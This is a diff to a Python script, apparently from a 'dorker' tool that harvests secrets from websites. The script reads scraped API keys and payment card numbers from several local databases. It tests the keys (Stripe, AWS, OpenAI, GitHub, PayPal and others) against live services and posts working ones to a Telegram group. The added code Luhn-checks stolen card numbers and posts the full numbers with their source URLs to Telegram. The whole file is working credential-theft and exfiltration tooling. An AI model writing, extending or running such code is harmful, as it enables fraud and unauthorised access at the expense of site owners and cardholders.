@@ -1,23 +1,21 @@
 #!/usr/bin/env python3
-"""Batch-validate recent found_secrets using KeyValidator.
+"""Batch-validate found_secrets across ALL databases.
 
-Usage: python3 scripts/validate_found_secrets.py --limit 200 --concurrency 5 --dry-run
+Usage:
+    python3 scripts/validate_found_secrets.py [--concurrency 3] [--dry-run]
 
-This script will:
-- Load recent secrets from the DB
-- Attempt to detect key types in each secret value
-- Validate detected keys with KeyValidator
-- Persist live keys into key_validations (KeyValidator handles this)
-- Delete secret rows that are determined to be dead/false-positives
-
-Run this on the dorker host (where network access and the DB exist).
+- Scans dorker.db, dorker_cards.db, dorker_scanner.db
+- Uses the stored secret_type directly (no accidental regex re-matching)
+- Normalises type names where the DB value differs from the validator key
+- Validates keys that have a validator → posts live to Telegram, deletes dead
+- Luhn-checks card PANs and posts valid ones directly to Telegram
 """
 import argparse
 import asyncio
 import logging
 import os
+import sqlite3
 import sys
-from typing import List, Dict
 
 sys.path.insert(0, os.path.dirname(os.path.dirname(__file__)))
 
@@ -27,107 +25,209 @@ try:
 except ImportError:
     pass
 
-from persistence import DorkerDB
 from key_validator import KeyValidator
 from reporter import TelegramReporter
 from config_v3 import DorkerConfig
+from persistence import DorkerDB
 
 logging.basicConfig(level=logging.INFO)
 logger = logging.getLogger("validate_secrets")
 
+# Map DB secret_type → validator key name (where they differ)
+TYPE_NORMALIZATION = {
+    "sendgrid_key":      "sendgrid",
+    "sendgrid":          "sendgrid",
+    "github_token":      "github_token",
+    "github_pat":        "github_pat",
+    "github_oauth":      "github_oauth",
+    "gcp_key":           "google_api",
+    "gcp_oauth_client":  "google_api",
+    "telegram_bot":      "telegram_bot",
+    "discord_bot":       "discord_bot",
+    "discord_webhook":   "discord_bot",
+    "slack_bot":         "slack_bot",
+    "slack_token":       "slack_bot",
+    "slack_webhook":     "slack_user",
+    "shopify_token":     "shopify_token",
+    "stripe_sk":         "stripe_sk",
+    "stripe_sk_test":    "stripe_sk_test",
+    "stripe_rk":         "stripe_rk",
+    "stripe_pk":         "stripe_pk",
+    "stripe_pk_test":    "stripe_pk_test",
+    "checkout_sk":       "checkout_sk",
+    "openai_key":        "openai_key",
+    "anthropic_key":     "anthropic_key",
+    "twilio_sid":        "twilio_sid",
+    "mailgun":           "mailgun",
+    "aws_access":        "aws_access",
+    "square_access":     "square_access",
+    "razorpay_key":      "razorpay_key",
+    "paypal_client":     "paypal_client",
+    "braintree_token":   "braintree_token",
+}
 
-async def validate_loop(limit: int, concurrency: int, dry_run: bool):
+# Card PAN types — post directly (Luhn check), no API validation
+CARD_TYPES = frozenset({
+    "visa_pan", "mastercard_pan", "amex_pan", "discover_pan",
+    "diners_pan", "jcb_pan", "unionpay_pan", "visa_card",
+})
+
+DATABASES = ["dorker.db", "dorker_cards.db", "dorker_scanner.db"]
+
+
+def _luhn_ok(number: str) -> bool:
+    n = [int(c) for c in number if c.isdigit()]
+    if not (13 <= len(n) <= 19):
+        return False
+    total = 0
+    for i, d in enumerate(reversed(n)):
+        if i % 2 == 1:
+            d *= 2
+            if d > 9:
+                d -= 9
+        total += d
+    return total % 10 == 0
+
+
+async def validate_loop(concurrency: int, dry_run: bool):
     config = DorkerConfig()
-    db = DorkerDB(config.sqlite_db_path)
+    base_dir = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
+
     reporter = TelegramReporter(
         bot_token=config.telegram_bot_token,
         chat_id=config.telegram_group_id or config.telegram_chat_id,
     ) if not dry_run else None
-    kv = KeyValidator(config=config, reporter=reporter, db=db)
+
+    main_db = DorkerDB(config.sqlite_db_path)
+    kv = KeyValidator(config=config, reporter=reporter, db=main_db)
     kv.concurrent = concurrency
     kv._sem = asyncio.Semaphore(concurrency)
 
-    # Types that have proper validators and are worth checking
-    VALIDATABLE_TYPES = set(kv._validators.keys())
+    validatable = set(kv._validators.keys())
+    total_live = total_dead = total_cards = total_skip = 0
 
-    secrets = db.get_secrets(limit=limit)
-    logger.info(f"Loaded {len(secrets)} secrets (limit={limit})")
-
-    to_check = []
-    for s in secrets:
-        sid = s.get("id")
-        val = s.get("value", "")
-        url = s.get("url", "")
-        # Use DB secret_type directly — do NOT use detect_keys() here because
-        # vague regex patterns (pagerduty, datadog etc.) would accidentally
-        # match noise values and cause false-positive deletions.
-        st = s.get("secret_type", "")
-        if not st or st not in VALIDATABLE_TYPES:
-            # No validator for this type — skip (keep as-is)
+    for dbfile in DATABASES:
+        dbpath = os.path.join(base_dir, dbfile)
+        if not os.path.exists(dbpath):
+            logger.info(f"Skipping missing DB: {dbfile}")
             continue
-        if not val or len(val.strip()) < 8:
-            continue
-        to_check.append({"id": sid, "type": st, "value": val, "url": url})
 
-    logger.info(f"Prepared {len(to_check)} candidate key checks (validatable types only)")
+        logger.info(f"\n{'='*55}\nScanning: {dbfile}\n{'='*55}")
+        conn = sqlite3.connect(dbpath)
+        conn.row_factory = sqlite3.Row
 
-    async def _check_item(item):
-        sid = item["id"]
-        ktype = item["type"]
-        kvalue = item["value"]
-        url = item.get("url", "")
         try:
-            # Use validate_and_report directly — it validates, posts live keys
-            # to Telegram, and persists. Single call avoids _checked dedup issue.
-            res = await kv.validate_and_report(ktype, kvalue, url)
+            rows = conn.execute(
+                "SELECT id, url, secret_type, value FROM found_secrets ORDER BY id DESC"
+            ).fetchall()
         except Exception as e:
-            logger.exception(f"Validate exception for id={sid} type={ktype}: {e}")
-            return {"id": sid, "live": False, "error": str(e)}
+            logger.warning(f"  Can't read found_secrets from {dbfile}: {e}")
+            conn.close()
+            continue
 
-        if res.is_live:
-            logger.info(f"LIVE: id={sid} type={ktype} (confidence={res.confidence})")
-            return {"id": sid, "live": True, "result": res}
-        elif res.is_live is False:
-            logger.info(f"DEAD: id={sid} type={ktype}")
-            if not dry_run:
-                deleted = db.delete_secret_by_id(sid)
-                if deleted:
-                    logger.debug(f"Deleted secret id={sid} from DB")
-            return {"id": sid, "live": False}
-        else:
-            logger.debug(f"NO VALIDATOR: id={sid} type={ktype} — keeping")
-            return {"id": sid, "live": None}
+        logger.info(f"  {len(rows)} rows to inspect")
 
-    # Run checks with concurrency
-    sem = asyncio.Semaphore(concurrency)
+        sem = asyncio.Semaphore(concurrency)
 
-    async def worker(it):
-        async with sem:
-            return await _check_item(it)
+        async def _process_card(row, conn_ref):
+            nonlocal total_cards, total_skip
+            val = (row["value"] or "").strip()
+            digits = "".join(c for c in val if c.isdigit())
+            if _luhn_ok(digits):
+                if reporter and not dry_run:
+                    try:
+                        await reporter.send_message(
+                            f"💳 <b>CARD NUMBER FOUND</b>\n"
+                            f"Type: <b>{row['secret_type']}</b>\n"
+                            f"Number: <code>{digits}</code>\n"
+                            f"Source: <code>{(row['url'] or '')[:120]}</code>"
+                        )
+                        total_cards += 1
+                        logger.info(f"  CARD: {row['secret_type']} {digits[:6]}****")
+                        return
+                    except Exception as e:
+                        logger.debug(f"  Card post error: {e}")
+            total_skip += 1
 
-    tasks = [worker(it) for it in to_check]
-    results = await asyncio.gather(*tasks)
+        async def _process_key(row, conn_ref):
+            nonlocal total_live, total_dead, total_skip
+            sid = row["id"]
+            stype = row["secret_type"] or ""
+            val = (row["value"] or "").strip()
+            url = row["url"] or ""
 
-    # Summary
-    live = [r for r in results if r.get("live") is True]
-    dead = [r for r in results if r.get("live") is False]
-    unknown = [r for r in results if r.get("live") is None]
+            validator_type = TYPE_NORMALIZATION.get(stype)
+            if not validator_type or validator_type not in validatable:
+                total_skip += 1
+                return
+
+            logger.info(f"  Checking {stype} (as {validator_type}) id={sid}")
+            try:
+                async with sem:
+                    result = await kv.validate_and_report(validator_type, val, url)
+            except Exception as e:
+                logger.debug(f"  Validate error id={sid}: {e}")
+                total_skip += 1
+                return
+
+            if result.is_live is True:
+                logger.info(f"  ✅ LIVE: {stype} id={sid}")
+                total_live += 1
+            elif result.is_live is False:
+                logger.info(f"  🗑️  DEAD: {stype} id={sid} — purging")
+                if not dry_run:
+                    try:
+                        conn_ref.execute("DELETE FROM found_secrets WHERE id=?", (sid,))
+                        conn_ref.commit()
+                    except Exception as e:
+                        logger.debug(f"  Delete error: {e}")
+                total_dead += 1
+            else:
+                total_skip += 1
+
+        tasks = []
+        for row in rows:
+            stype = row["secret_type"] or ""
+            val = (row["value"] or "").strip()
+            if not val or len(val) < 8:
+                total_skip += 1
+                continue
+            if stype in CARD_TYPES:
+                tasks.append(_process_card(row, conn))
+            else:
+                tasks.append(_process_key(row, conn))
+
+        await asyncio.gather(*tasks)
+        conn.close()
+
+    # Final summary
     logger.info(
-        f"Validation complete: {len(live)} live, {len(dead)} dead, "
-        f"{len(unknown)} no-validator (of {len(results)})"
+        f"\n{'='*55}\n"
+        f"DONE  live={total_live}  dead_purged={total_dead}  "
+        f"cards_posted={total_cards}  skipped={total_skip}\n"
+        f"{'='*55}"
     )
+    if reporter and not dry_run and (total_live + total_dead + total_cards) > 0:
+        try:
+            await reporter.send_message(
+                f"🧹 <b>Backfill Validation Complete</b>\n"
+                f"✅ Live keys: {total_live}\n"
+                f"🗑️ Dead purged: {total_dead}\n"
+                f"💳 Cards posted: {total_cards}"
+            )
+        except Exception:
+            pass
 
     await kv.close()
 
 
 def main():
     parser = argparse.ArgumentParser()
-    parser.add_argument("--limit", type=int, default=200)
-    parser.add_argument("--concurrency", type=int, default=5)
-    parser.add_argument("--dry-run", action="store_true")
+    parser.add_argument("--concurrency", type=int, default=3)
+    parser.add_argument("--dry-run", action="store_true",
+                        help="Validate but don't post to Telegram or delete rows")
     args = parser.parse_args()
-
-    asyncio.run(validate_loop(args.limit, args.concurrency, args.dry_run))
+    asyncio.run(validate_loop(args.concurrency, args.dry_run))
 
 
 if __name__ == "__main__":
